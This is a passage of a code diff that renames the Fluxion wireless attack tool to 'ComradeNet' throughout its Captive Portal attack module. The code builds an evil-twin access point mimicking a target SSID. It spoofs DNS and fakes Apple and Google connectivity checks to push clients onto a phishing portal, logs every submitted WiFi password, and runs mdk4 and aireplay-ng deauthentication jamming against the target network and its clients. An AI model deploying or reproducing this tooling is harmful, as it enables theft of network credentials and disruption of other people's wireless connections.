-    "$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+    "$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
   sandbox_remove_workfile \
-    "$FLUXIONWorkspacePath/fluxion_captive_portal_dns.py"
-  sandbox_remove_workfile "$FLUXIONWorkspacePath/lighttpd.conf"
+    "$COMRADENETWorkspacePath/comradenet_captive_portal_dns.py"
+  sandbox_remove_workfile "$COMRADENETWorkspacePath/lighttpd.conf"
   rm -f "$CaptivePortalKeaLeases" "$CaptivePortalKeaLeases.2"
-  sandbox_remove_workfile "$FLUXIONWorkspacePath/captive_portal/check.php"
-  sandbox_remove_workfile "$FLUXIONWorkspacePath/captive_portal"
+  sandbox_remove_workfile "$COMRADENETWorkspacePath/captive_portal/check.php"
+  sandbox_remove_workfile "$COMRADENETWorkspacePath/captive_portal"
 
   # Only reset the AP if one has been defined.
   if [ "$CaptivePortalAPService" -a "$(type -t ap_service_reset)" ]; then
@@ -831,12 +831,12 @@ captive_portal_sed_replacement() {
 
 # Create different settings required for the script
 captive_portal_set_attack() {
-  local -r attackPath="$FLUXIONPath/attacks/Captive Portal"
+  local -r attackPath="$COMRADENETPath/attacks/Captive Portal"
   # Load and set the captive portal user interface to the workspace.
   # Check whether it's a custom, generic, or invalid portal.
   if [ -d "$attackPath/sites/$CaptivePortalUserInterface.portal" ]; then
     cp -r "$attackPath/sites/$CaptivePortalUserInterface.portal" \
-      "$FLUXIONWorkspacePath/captive_portal"
+      "$COMRADENETWorkspacePath/captive_portal"
   elif [ -f "$attackPath/generic/languages/$CaptivePortalUserInterface.lang" ]; then
     source "$attackPath/generic/languages/$CaptivePortalUserInterface.lang"
     captive_portal_generic
@@ -845,11 +845,11 @@ captive_portal_set_attack() {
   fi
 
   local sedSSID sedMAC sedChannel
-  sedSSID=$(captive_portal_sed_replacement "$(captive_portal_html_escape "$FluxionTargetSSID")")
-  sedMAC=$(captive_portal_sed_replacement "$(captive_portal_html_escape "$FluxionTargetMAC")")
-  sedChannel=$(captive_portal_sed_replacement "$(captive_portal_html_escape "$FluxionTargetChannel")")
+  sedSSID=$(captive_portal_sed_replacement "$(captive_portal_html_escape "$ComradeNetTargetSSID")")
+  sedMAC=$(captive_portal_sed_replacement "$(captive_portal_html_escape "$ComradeNetTargetMAC")")
+  sedChannel=$(captive_portal_sed_replacement "$(captive_portal_html_escape "$ComradeNetTargetChannel")")
 
-  find "$FLUXIONWorkspacePath/captive_portal/" -type f -exec \
+  find "$COMRADENETWorkspacePath/captive_portal/" -type f -exec \
     sed -i -e 's/$APTargetSSID/'"$sedSSID"'/g; s/$APTargetMAC/'"$sedMAC"'/g; s/$APTargetChannel/'"$sedChannel"'/g' {} \;
 
 
@@ -858,16 +858,16 @@ captive_portal_set_attack() {
   local authenticatorFiles=("authenticator.php" "check.php" "update.php")
 
   for authenticatorFile in "${authenticatorFiles[@]}"; do
-    cp "$FLUXIONPath/attacks/Captive Portal/lib/$authenticatorFile" \
-      "$FLUXIONWorkspacePath/captive_portal/$authenticatorFile"
-    sed -i -e 's/\$FLUXIONWorkspacePath/'"${FLUXIONWorkspacePath//\//\\\/}"'/g' \
-      "$FLUXIONWorkspacePath/captive_portal/$authenticatorFile"
-    chmod u+x "$FLUXIONWorkspacePath/captive_portal/$authenticatorFile"
+    cp "$COMRADENETPath/attacks/Captive Portal/lib/$authenticatorFile" \
+      "$COMRADENETWorkspacePath/captive_portal/$authenticatorFile"
+    sed -i -e 's/\$COMRADENETWorkspacePath/'"${COMRADENETWorkspacePath//\//\\\/}"'/g' \
+      "$COMRADENETWorkspacePath/captive_portal/$authenticatorFile"
+    chmod u+x "$COMRADENETWorkspacePath/captive_portal/$authenticatorFile"
   done
 
   # Add the files for captive portal internet connectivity checks.
-  cp -r "$FLUXIONPath/attacks/Captive Portal/lib/connectivity responses/" \
-    "$FLUXIONWorkspacePath/captive_portal/connectivity_responses"
+  cp -r "$COMRADENETPath/attacks/Captive Portal/lib/connectivity responses/" \
+    "$COMRADENETWorkspacePath/captive_portal/connectivity_responses"
 
 
   # AP Service: Prepare service for an attack.
@@ -875,9 +875,9 @@ captive_portal_set_attack() {
     ap_service_prep \
       "$CaptivePortalAccessPointInterface" \
       "$CaptivePortalGatewayAddress" \
-      "$FluxionTargetSSID" \
-      "$FluxionTargetRogueMAC" \
-      "${CaptivePortalAccessPointChannel:-$FluxionTargetChannel}"
+      "$ComradeNetTargetSSID" \
+      "$ComradeNetTargetRogueMAC" \
+      "${CaptivePortalAccessPointChannel:-$ComradeNetTargetChannel}"
 
     CaptivePortalAccessInterface=$APServiceAccessInterface
   fi
@@ -922,11 +922,11 @@ captive_portal_set_attack() {
     ]
   }
 }\
-" >"$FLUXIONWorkspacePath/kea-dhcp4.conf"
+" >"$COMRADENETWorkspacePath/kea-dhcp4.conf"
 
   # Generate configuration for a lighttpd web-server.
   echo "\
-server.document-root = \"$FLUXIONWorkspacePath/captive_portal/\"
+server.document-root = \"$COMRADENETWorkspacePath/captive_portal/\"
 
 server.modules = (
     \"mod_access\",
@@ -937,13 +937,13 @@ server.modules = (
     \"mod_rewrite\"
 )
 
-accesslog.filename = \"$FLUXIONWorkspacePath/lighttpd.log\"
+accesslog.filename = \"$COMRADENETWorkspacePath/lighttpd.log\"
 
 fastcgi.server = (
     \".php\" => (
         (
             \"bin-path\" => \"/usr/bin/php-cgi\",
-            \"socket\" => \"/tmp/fluxspace/php.socket\"
+            \"socket\" => \"/tmp/comradenet/php.socket\"
         )
     )
 )
@@ -978,16 +978,16 @@ index-file.names = (
     \"index.html\",
     \"index.php\"
 )
-" >"$FLUXIONWorkspacePath/lighttpd.conf"
+" >"$COMRADENETWorkspacePath/lighttpd.conf"
 
   # Configure lighttpd's SSL only if we've got a certificate and its key.
-  if [ -f "$FLUXIONWorkspacePath/server.pem" -a -s "$FLUXIONWorkspacePath/server.pem" ]; then
+  if [ -f "$COMRADENETWorkspacePath/server.pem" -a -s "$COMRADENETWorkspacePath/server.pem" ]; then
     echo "\
 \$SERVER[\"socket\"] == \":443\" {
     ssl.engine = \"enable\"
-    ssl.pemfile = \"$FLUXIONWorkspacePath/server.pem\"
+    ssl.pemfile = \"$COMRADENETWorkspacePath/server.pem\"
 }
-" >>"$FLUXIONWorkspacePath/lighttpd.conf"
+" >>"$COMRADENETWorkspacePath/lighttpd.conf"
   fi
 
   if [ "$CaptivePortalConnectivity" = "emulated" ]; then
@@ -995,16 +995,16 @@ index-file.names = (
 # The following will emulate Apple's and Google's internet connectivity checks.
 # This should help with no-internet-connection warnings in some devices.
 \$HTTP[\"host\"] == \"captive.apple.com\" { # Respond with Apple's captive response.
-    server.document-root = \"$FLUXIONWorkspacePath/captive_portal/connectivity_responses/Apple/\"
+    server.document-root = \"$COMRADENETWorkspacePath/captive_portal/connectivity_responses/Apple/\"
 }
 
 # Respond with Google's captive response on certain domains.
 # Domains: www.google.com, clients[0-9].google.com, connectivitycheck.gstatic.com, connectivitycheck.android.com, android.clients.google.com, alt[0-9]-mtalk.google.com, mtalk.google.com
 \$HTTP[\"host\"] =~ \"((www|(android\.)?clients[0-9]*|(alt[0-9]*-)?mtalk)\.google|connectivitycheck\.(android|gstatic))\.com\" {
-    server.document-root = \"$FLUXIONWorkspacePath/captive_portal/connectivity_responses/Google/\"
+    server.document-root = \"$COMRADENETWorkspacePath/captive_portal/connectivity_responses/Google/\"
     url.rewrite-once = ( \"^/generate_204\$\" => \"generate_204.php\" )
 }
-" >>"$FLUXIONWorkspacePath/lighttpd.conf"
+" >>"$COMRADENETWorkspacePath/lighttpd.conf"
   else
     echo "\
 # Redirect all traffic to the captive portal when not emulating a connection.
@@ -1014,7 +1014,7 @@ index-file.names = (
         \"^/(.*)\" => \"http://captive.gateway.lan/\",
     )
 }
-" >>"$FLUXIONWorkspacePath/lighttpd.conf"
+" >>"$COMRADENETWorkspacePath/lighttpd.conf"
   fi
 
   # Create a temporary hosts file to be used with dnsspoof
@@ -1023,11 +1023,11 @@ ${CaptivePortalGatewayAddress}	*.*
 172.217.5.238	google.com
 172.217.13.78	clients3.google.com
 172.217.13.78	clients4.google.com
-" >"$FLUXIONWorkspacePath/hosts"
+" >"$COMRADENETWorkspacePath/hosts"
 
-  #chmod +x "$FLUXIONWorkspacePath/fluxion_captive_portal_dns.py"
+  #chmod +x "$COMRADENETWorkspacePath/comradenet_captive_portal_dns.py"
 
-  local -r targetSSIDCleanNormalized=${FluxionTargetSSIDClean//"/\\"}
+  local -r targetSSIDCleanNormalized=${ComradeNetTargetSSIDClean//"/\\"}
   # Attack arbiter script
   echo "\
 #!/usr/bin/env bash
@@ -1044,7 +1044,7 @@ handle_abort_authenticator() {
 trap signal_stop_attack SIGINT SIGHUP
 trap handle_abort_authenticator SIGABRT
 
-echo -n \"0\"> \"$FLUXIONWorkspacePath/hit.txt\"
+echo -n \"0\"> \"$COMRADENETWorkspacePath/hit.txt\"
 
 # Assure we've got a directory to store net logs into.
 if [ ! -d \"$CaptivePortalNetLog\" ]; then
@@ -1097,30 +1097,30 @@ while [ \$AuthenticatorState = \"running\" ]; do
         ih=
     fi
 
-    if [ -f \"$FLUXIONWorkspacePath/pwdattempt.txt\" -a -s \"$FLUXIONWorkspacePath/pwdattempt.txt\" ]; then
+    if [ -f \"$COMRADENETWorkspacePath/pwdattempt.txt\" -a -s \"$COMRADENETWorkspacePath/pwdattempt.txt\" ]; then
         # Save any new password attempt.
-        cat \"$FLUXIONWorkspacePath/pwdattempt.txt\" >> \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$FluxionTargetMAC.log\"
+        cat \"$COMRADENETWorkspacePath/pwdattempt.txt\" >> \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$ComradeNetTargetMAC.log\"
 
         # Clear logged password attempt.
-        echo -n > \"$FLUXIONWorkspacePath/pwdattempt.txt\"
+        echo -n > \"$COMRADENETWorkspacePath/pwdattempt.txt\"
     fi
 
-    if [ -s \"$FLUXIONWorkspacePath/ip_hits\" ]; then
-        cat \"$FLUXIONWorkspacePath/ip_hits\" >> \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$FluxionTargetMAC-IP.log\"
-        echo \" \" >> \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$FluxionTargetMAC-IP.log\"
-        echo -n > \"$FLUXIONWorkspacePath/ip_hits\"
+    if [ -s \"$COMRADENETWorkspacePath/ip_hits\" ]; then
+        cat \"$COMRADENETWorkspacePath/ip_hits\" >> \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$ComradeNetTargetMAC-IP.log\"
+        echo \" \" >> \"$CaptivePortalPassLog/$targetSSIDCleanNormalized-$ComradeNetTargetMAC-IP.log\"
+        echo -n > \"$COMRADENETWorkspacePath/ip_hits\"
     fi
 
-" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+" >>"$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
 
   # The portal does not check passwords. Every submitted value is logged
   # and accepted, and the portal keeps running for the next client.
-  local -r staticSSID=$(printf "%q" "$FluxionTargetSSID" | sed -r 's/\\\ / /g' | sed -r "s/\\\'/\'/g")
+  local -r staticSSID=$(printf "%q" "$ComradeNetTargetSSID" | sed -r 's/\\\ / /g' | sed -r "s/\\\'/\'/g")
 
   # Show the rogue AP channel separately only when it differs from the target's.
-  local -r rogueAPChannel="${CaptivePortalAccessPointChannel:-$FluxionTargetChannel}"
+  local -r rogueAPChannel="${CaptivePortalAccessPointChannel:-$ComradeNetTargetChannel}"
   local apChannelInfoLine=""
-  if [ "$rogueAPChannel" != "$FluxionTargetChannel" ]; then
+  if [ "$rogueAPChannel" != "$ComradeNetTargetChannel" ]; then
     apChannelInfoLine="    echo -e \"    AP Channel .....: ${CWht}${rogueAPChannel}${CClr}\""
   fi
 
@@ -1128,16 +1128,16 @@ while [ \$AuthenticatorState = \"running\" ]; do
     echo
     echo -e \"  ACCESS POINT:\"
     printf  \"    SSID ...........: $CWht%s$CClr\\n\" \"$staticSSID\"
-    echo -e \"    MAC ............: $CYel$FluxionTargetMAC$CClr\"
-    echo -e \"    Channel ........: $CWht$FluxionTargetChannel$CClr\"
+    echo -e \"    MAC ............: $CYel$ComradeNetTargetMAC$CClr\"
+    echo -e \"    Channel ........: $CWht$ComradeNetTargetChannel$CClr\"
 $apChannelInfoLine
-    echo -e \"    Vendor .........: $CGrn${FluxionTargetMaker:-UNKNOWN}$CClr\"
+    echo -e \"    Vendor .........: $CGrn${ComradeNetTargetMaker:-UNKNOWN}$CClr\"
     echo -e \"    Runtime ........: $CBlu\$ih\$h:\$im\$m:\$is\$s$CClr\"
-    echo -e \"    Attempts .......: $CRed\$(cat $FLUXIONWorkspacePath/hit.txt)$CClr\"
+    echo -e \"    Attempts .......: $CRed\$(cat $COMRADENETWorkspacePath/hit.txt)$CClr\"
     echo -e \"    Clients ........: $CBlu\$(awk -F, 'NR>1 && \$10==0 {print \$2}' \"$CaptivePortalKeaLeases\" 2>/dev/null | sort| uniq | wc -l)$CClr\"
     echo
     echo -e \"  CLIENTS ONLINE:\"
-" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+" >>"$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
 
   if [ "$CaptivePortalAPService" = "airbase-ng" ]; then
     echo "
@@ -1166,7 +1166,7 @@ $apChannelInfoLine
         echo -e \"$CGrn\$x) $CRed\$LeaseIP $CYel\$LeaseMAC $CGrn\$LeaseHost $CClr($CBlu\$LeaseMID$CClr)\"
     done <<< \"\$CaptivePortalLeaseMACs\"
 
-    echo -ne \"\033[J\033[u\"" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+    echo -ne \"\033[J\033[u\"" >>"$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
   else
     echo "
     CaptivePortalStationMACs=\$(iw dev \"$CaptivePortalAccessInterface\" station dump 2>/dev/null | awk '/^Station/ {print tolower(\$2)}' | sort -u)
@@ -1207,11 +1207,11 @@ $apChannelInfoLine
         echo -e \"$CGrn\$y) $CYel\$StationMAC $CClr($CBlu\$StationMID$CClr)\"
     done <<< \"\$CaptivePortalStationMACs\"
 
-    echo -ne \"\033[J\033[u\"" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+    echo -ne \"\033[J\033[u\"" >>"$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
   fi
 
   echo "
-    sleep 1" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+    sleep 1" >>"$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
 
   echo "
 done
@@ -1219,9 +1219,9 @@ done
 # The loop only ends when the attack is stopped. The portal stays on.
 tput cnorm 2>/dev/null
 exit 0
-" >>"$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+" >>"$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
 
-  chmod +x "$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+  chmod +x "$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
 }
 
 # Generate the contents for a generic web interface.
@@ -1229,9 +1229,9 @@ exit 0
 # in generic/portal/ and are copied into the workspace, then the language
 # strings and the network name are filled in.
 captive_portal_generic() {
-  local -r htmlSSID=$(captive_portal_html_escape "$FluxionTargetSSID")
-  local -r portalPath="$FLUXIONWorkspacePath/captive_portal"
-  local -r sourcePath="$FLUXIONPath/attacks/Captive Portal/generic/portal"
+  local -r htmlSSID=$(captive_portal_html_escape "$ComradeNetTargetSSID")
+  local -r portalPath="$COMRADENETWorkspacePath/captive_portal"
+  local -r sourcePath="$COMRADENETPath/attacks/Captive Portal/generic/portal"
 
   mkdir -p "$portalPath"
   cp -r "$sourcePath/." "$portalPath/"
@@ -1265,9 +1265,9 @@ captive_portal_generic() {
 }
 
 captive_portal_unset_routes() {
-  if [ -f "$FLUXIONIPTablesBackup" ]; then
-    iptables-restore <"$FLUXIONIPTablesBackup" \
-      &>> $FLUXIONOutputDevice
+  if [ -f "$COMRADENETIPTablesBackup" ]; then
+    iptables-restore <"$COMRADENETIPTablesBackup" \
+      &>> $COMRADENETOutputDevice
   else
     iptables --flush
     iptables --table nat --flush
@@ -1276,11 +1276,11 @@ captive_portal_unset_routes() {
   fi
 
   # Restore system's original forwarding state
-  if [ -f "$FLUXIONWorkspacePath/ip_forward" ]; then
+  if [ -f "$COMRADENETWorkspacePath/ip_forward" ]; then
     sysctl -w net.ipv4.ip_forward=$(
-      cat "$FLUXIONWorkspacePath/ip_forward"
-    ) &>> $FLUXIONOutputDevice
-    sandbox_remove_workfile "$FLUXIONWorkspacePath/ip_forward"
+      cat "$COMRADENETWorkspacePath/ip_forward"
+    ) &>> $COMRADENETOutputDevice
+    sandbox_remove_workfile "$COMRADENETWorkspacePath/ip_forward"
   fi
 
   if [ "$CaptivePortalAccessInterface" ] && [ "$CaptivePortalGatewayAddress" ]; then
@@ -1296,10 +1296,10 @@ captive_portal_set_routes() {
   ip addr add "$CaptivePortalGatewayAddress/24" dev "$CaptivePortalAccessInterface" 2>/dev/null
 
   # Save the system's routing state to restore later.
-  cp "/proc/sys/net/ipv4/ip_forward" "$FLUXIONWorkspacePath/ip_forward"
+  cp "/proc/sys/net/ipv4/ip_forward" "$COMRADENETWorkspacePath/ip_forward"
 
   # Activate system IPV4 packet routing/forwarding.
-  sysctl -w net.ipv4.ip_forward=1 &>$FLUXIONOutputDevice
+  sysctl -w net.ipv4.ip_forward=1 &>$COMRADENETOutputDevice
 
   iptables --flush
   iptables --table nat --flush
@@ -1329,34 +1329,34 @@ captive_portal_stop_interface() {
 
 captive_portal_start_interface() {
   if [ "$CaptivePortalAPService" ]; then
-    echo -e "$FLUXIONVLine $CaptivePortalStaringAPServiceNotice"
+    echo -e "$COMRADENETVLine $CaptivePortalStaringAPServiceNotice"
     ap_service_start || return 1
   else
-    fluxion_header
+    comradenet_header
 
-    echo -e "$FLUXIONVLine Configuration for external access point device:"
+    echo -e "$COMRADENETVLine Configuration for external access point device:"
     echo
 
-    fluxion_target_show
+    comradenet_target_show
 
-    echo -e "$FLUXIONVLine IPv4 Address: ${CaptivePortalGatewayAddress%.*}.2/24"
-    echo -e "$FLUXIONVLine IPv6 Address: Disabled"
-    echo -e "$FLUXIONVLine  DHCP Server: $CaptivePortalGatewayAddress"
-    echo -e "$FLUXIONVLine   DNS Server: $CaptivePortalGatewayAddress"
+    echo -e "$COMRADENETVLine IPv4 Address: ${CaptivePortalGatewayAddress%.*}.2/24"
+    echo -e "$COMRADENETVLine IPv6 Address: Disabled"
+    echo -e "$COMRADENETVLine  DHCP Server: $CaptivePortalGatewayAddress"
+    echo -e "$COMRADENETVLine   DNS Server: $CaptivePortalGatewayAddress"
     echo
 
-    echo -e "$FLUXIONVLine ${CYel}Assure external AP device is available & configured before continuing!${CClr}"
-    if [ ! "$FLUXIONAuto" ]; then
+    echo -e "$COMRADENETVLine ${CYel}Assure external AP device is available & configured before continuing!${CClr}"
+    if [ ! "$COMRADENETAuto" ]; then
       read -n1 -p "Press any key to continue... " bullshit
     fi
   fi
 
-  echo -e "$FLUXIONVLine $CaptivePortalStaringAPRoutesNotice"
+  echo -e "$COMRADENETVLine $CaptivePortalStaringAPRoutesNotice"
   captive_portal_set_routes &
   sleep 3
 
-  fuser -n tcp -k 53 67 80 443 &>> $FLUXIONOutputDevice
-  fuser -n udp -k 53 67 80 443 &>> $FLUXIONOutputDevice
+  fuser -n tcp -k 53 67 80 443 &>> $COMRADENETOutputDevice
+  fuser -n udp -k 53 67 80 443 &>> $COMRADENETOutputDevice
 }
 
 
@@ -1367,11 +1367,11 @@ if [ ! "$CaptivePortalCLIArguments" ]; then
   if ! CaptivePortalCLIArguments=$(
     getopt --options="a:j:s:c:u:h:n" \
       --longoptions="ap:,jammer:,ssl:,connectivity:,ui:,hash:,network-manager" \
-      --name="Captive Portal V$FLUXIONVersion.$FLUXIONRevision" -- "$@"
+      --name="Captive Portal V$COMRADENETVersion.$COMRADENETRevision" -- "$@"
     ); then
     echo -e "${CRed}Aborted$CClr, parameter error detected..."
     sleep 5
-    fluxion_handle_exit
+    comradenet_handle_exit
   fi
 
   declare -r CaptivePortalCLIArguments=$CaptivePortalCLIArguments
@@ -1407,7 +1407,7 @@ done
 
 
 # ============================================================ #
-# ===================== < Fluxion Hooks > ==================== #
+# ===================== < ComradeNet Hooks > ==================== #
 # ============================================================ #
 unprep_attack() {
   CaptivePortalState="Not Ready"
@@ -1429,16 +1429,16 @@ unprep_attack() {
 # the SSID is typed before the attack menu, and the MAC and channel are fixed
 # defaults, so there is no target to pick and no jammer.
 captive_portal_apply_fixed_target() {
-  FluxionTargetSSID="${FLUXIONPortalSSID:-$FLUXIONPortalAutoSSID}"
-  FluxionTargetMAC="${FLUXIONPortalFixedMAC:-02:11:22:33:44:55}"
-  FluxionTargetRogueMAC="$FluxionTargetMAC"
-  FluxionTargetChannel="${FLUXIONPortalFixedChannel:-6}"
-  FluxionTargetEncryption="WPA2"
-  FluxionTargetMaker=""
-  FluxionTargetSSIDClean=$(fluxion_target_normalize_SSID)
+  ComradeNetTargetSSID="${COMRADENETPortalSSID:-$COMRADENETPortalAutoSSID}"
+  ComradeNetTargetMAC="${COMRADENETPortalFixedMAC:-02:11:22:33:44:55}"
+  ComradeNetTargetRogueMAC="$ComradeNetTargetMAC"
+  ComradeNetTargetChannel="${COMRADENETPortalFixedChannel:-6}"
+  ComradeNetTargetEncryption="WPA2"
+  ComradeNetTargetMaker=""
+  ComradeNetTargetSSIDClean=$(comradenet_target_normalize_SSID)
 
-  echo "Captive Portal fixed target: SSID=\"$FluxionTargetSSID\" MAC=$FluxionTargetMAC Channel=$FluxionTargetChannel" \
-    >> "$FLUXIONOutputDevice"
+  echo "Captive Portal fixed target: SSID=\"$ComradeNetTargetSSID\" MAC=$ComradeNetTargetMAC Channel=$ComradeNetTargetChannel" \
+    >> "$COMRADENETOutputDevice"
 }
 
 prep_attack() {
@@ -1451,7 +1451,7 @@ prep_attack() {
   option_deauth=""
   CaptivePortalAuthenticatorMode=""
   CaptivePortalHashPath=""
-  CaptivePortalAccessPointChannel="${FLUXIONPortalFixedChannel:-6}"
+  CaptivePortalAccessPointChannel="${COMRADENETPortalFixedChannel:-6}"
   CaptivePortalAPService="hostapd"
   CaptivePortalSSL="disabled"
   CaptivePortalConnectivity="disconnected"
@@ -1466,7 +1466,7 @@ prep_attack() {
     "set_attack"
   )
 
-  if ! fluxion_do_sequence captive_portal sequence[@]; then
+  if ! comradenet_do_sequence captive_portal sequence[@]; then
     return 1
   fi
 
@@ -1504,11 +1504,11 @@ load_attack() {
   # Rogue access point channel (may differ from the target's channel).
   CaptivePortalAccessPointChannel=${configuration[12]}
 
-  # Assure hash is relevant for fluxion's current target.
+  # Assure hash is relevant for comradenet's current target.
   # If the hash is no longer relevant, clear to force reset.
   if [ \
-    "$targetHashSSID" != "$FluxionTargetSSID" -o \
-    "$targetHashMAC" != "$FluxionTargetMAC" ]; then
+    "$targetHashSSID" != "$ComradeNetTargetSSID" -o \
+    "$targetHashMAC" != "$ComradeNetTargetMAC" ]; then
     CaptivePortalHashPath=""
   fi
 }
@@ -1530,8 +1530,8 @@ save_attack() {
   echo "$CaptivePortalHashPath" >> "$configurationPath"
 
   # Target to verify validity of hash on restore.
-  echo "$FluxionTargetSSID" >> "$configurationPath"
-  echo "$FluxionTargetMAC" >> "$configurationPath"
+  echo "$ComradeNetTargetSSID" >> "$configurationPath"
+  echo "$ComradeNetTargetMAC" >> "$configurationPath"
   
   # Captive portal jammer type.
   CaptivePortalJammerType="${option_deauth}"
@@ -1546,10 +1546,10 @@ save_attack() {
 
 captive_portal_stop_jammer_service() {
   if [ "$CaptivePortalJammerServiceXtermPID" ]; then
-    fluxion_kill_lineage $CaptivePortalJammerServiceXtermPID
+    comradenet_kill_lineage $CaptivePortalJammerServiceXtermPID
     CaptivePortalJammerServiceXtermPID=""
   fi
-  sandbox_remove_workfile "$FLUXIONWorkspacePath/mdk4_blacklist.lst"
+  sandbox_remove_workfile "$COMRADENETWorkspacePath/mdk4_blacklist.lst"
 }
 
 captive_portal_start_jammer_service() {
@@ -1559,11 +1559,11 @@ captive_portal_start_jammer_service() {
     return 0
   fi
 
-  echo -e "$FLUXIONVLine $CaptivePortalStartingJammerServiceNotice"
+  echo -e "$COMRADENETVLine $CaptivePortalStartingJammerServiceNotice"
 
   local currentMode=$(iw dev "$CaptivePortalJammerInterface" info 2>/dev/null | grep -oP 'type \K\w+')
   if [ "$currentMode" != "monitor" ]; then
-    interface_set_mode "$CaptivePortalJammerInterface" monitor &>> $FLUXIONOutputDevice
+    interface_set_mode "$CaptivePortalJammerInterface" monitor &>> $COMRADENETOutputDevice
     sleep 1
   fi
 
@@ -1575,7 +1575,7 @@ captive_portal_start_jammer_service() {
       ;;
     all)
       targetMode="all"
-      targetClients="${FluxionTargetClientsMAC[*]}"
+      targetClients="${ComradeNetTargetClientsMAC[*]}"
       ;;
     *)
       targetMode="subset"
@@ -1589,24 +1589,24 @@ captive_portal_start_jammer_service() {
 
   if [[ $option_deauth -eq 1 ]]; then
     if [ "$targetMode" = "subset" ]; then
-      printf '%s\n' $targetClients > "$FLUXIONWorkspacePath/mdk4_blacklist.lst"
-      fluxion_window_open CaptivePortalJammerServiceXtermPID \
-        "FLUXION AP Jammer Service [$FluxionTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
-        "mdk4 $CaptivePortalJammerInterface d -c $FluxionTargetChannel -b \"$FLUXIONWorkspacePath/mdk4_blacklist.lst\""
+      printf '%s\n' $targetClients > "$COMRADENETWorkspacePath/mdk4_blacklist.lst"
+      comradenet_window_open CaptivePortalJammerServiceXtermPID \
+        "COMRADENET AP Jammer Service [$ComradeNetTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
+        "mdk4 $CaptivePortalJammerInterface d -c $ComradeNetTargetChannel -b \"$COMRADENETWorkspacePath/mdk4_blacklist.lst\""
     else
-      fluxion_window_open CaptivePortalJammerServiceXtermPID \
-        "FLUXION AP Jammer Service [$FluxionTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
-        "mdk4 $CaptivePortalJammerInterface d -c $FluxionTargetChannel -B $FluxionTargetMAC"
+      comradenet_window_open CaptivePortalJammerServiceXtermPID \
+        "COMRADENET AP Jammer Service [$ComradeNetTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
+        "mdk4 $CaptivePortalJammerInterface d -c $ComradeNetTargetChannel -B $ComradeNetTargetMAC"
     fi
   elif [[ $option_deauth -eq 2 ]]; then
     if [ "$targetClients" ]; then
-      fluxion_window_open CaptivePortalJammerServiceXtermPID \
-        "FLUXION AP Jammer Service [$FluxionTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
-        "for client in $targetClients; do aireplay-ng -0 0 -a $FluxionTargetMAC -c \$client --ignore-negative-one $CaptivePortalJammerInterface & done; wait"
+      comradenet_window_open CaptivePortalJammerServiceXtermPID \
+        "COMRADENET AP Jammer Service [$ComradeNetTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
+        "for client in $targetClients; do aireplay-ng -0 0 -a $ComradeNetTargetMAC -c \$client --ignore-negative-one $CaptivePortalJammerInterface & done; wait"
     else
-      fluxion_window_open CaptivePortalJammerServiceXtermPID \
-        "FLUXION AP Jammer Service [$FluxionTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
-        "aireplay-ng -0 0 -a $FluxionTargetMAC --ignore-negative-one $CaptivePortalJammerInterface"
+      comradenet_window_open CaptivePortalJammerServiceXtermPID \
+        "COMRADENET AP Jammer Service [$ComradeNetTargetSSID]" "$BOTTOMRIGHT" "black" "#FF0009" \
+        "aireplay-ng -0 0 -a $ComradeNetTargetMAC --ignore-negative-one $CaptivePortalJammerInterface"
     fi
   fi
 }
@@ -1622,7 +1622,7 @@ captive_portal_resume_interface() {
 
 pause_attack() {
   if [ "$CaptivePortalState" != "Running" ]; then return 0; fi
-  echo "Pausing Captive Portal attack (target AP disappeared)." >> $FLUXIONOutputDevice
+  echo "Pausing Captive Portal attack (target AP disappeared)." >> $COMRADENETOutputDevice
   captive_portal_stop_jammer_service
   captive_portal_stop_interface
   CaptivePortalState="Paused"
@@ -1630,14 +1630,14 @@ pause_attack() {
 
 resume_attack() {
   if [ "$CaptivePortalState" != "Paused" ]; then return 0; fi
-  echo "Resuming Captive Portal attack (target AP reappeared)." >> $FLUXIONOutputDevice
+  echo "Resuming Captive Portal attack (target AP reappeared)." >> $COMRADENETOutputDevice
   captive_portal_resume_interface
   captive_portal_start_jammer_service
   CaptivePortalState="Running"
 }
 
 stop_attack() {
-  local -r CaptivePortalAuthSuccessFlag="$FLUXIONWorkspacePath/authenticator_success.flag"
+  local -r CaptivePortalAuthSuccessFlag="$COMRADENETWorkspacePath/authenticator_success.flag"
   local skip_authenticator_kill=0
 
   if [ -f "$CaptivePortalAuthSuccessFlag" ]; then
@@ -1660,40 +1660,40 @@ stop_attack() {
       CaptivePortalAuthenticatorServiceXtermPID=""
     fi
     
-    fluxion_kill_lineage "--signal SIGABRT" \
+    comradenet_kill_lineage "--signal SIGABRT" \
       "captive_portal_authenticator\\.sh" &> /dev/null
-    pkill -9 -f "$FLUXIONWorkspacePath/captive_portal_authenticator.sh" \
-      &>> $FLUXIONOutputDevice
+    pkill -9 -f "$COMRADENETWorkspacePath/captive_portal_authenticator.sh" \
+      &>> $COMRADENETOutputDevice
   fi
 
   captive_portal_stop_jammer_service
 
   # Kill captive portal web server log viewer.
   if [ "$CaptivePortalWebServiceXtermPID" ]; then
-    fluxion_kill_lineage $CaptivePortalWebServiceXtermPID
+    comradenet_kill_lineage $CaptivePortalWebServiceXtermPID
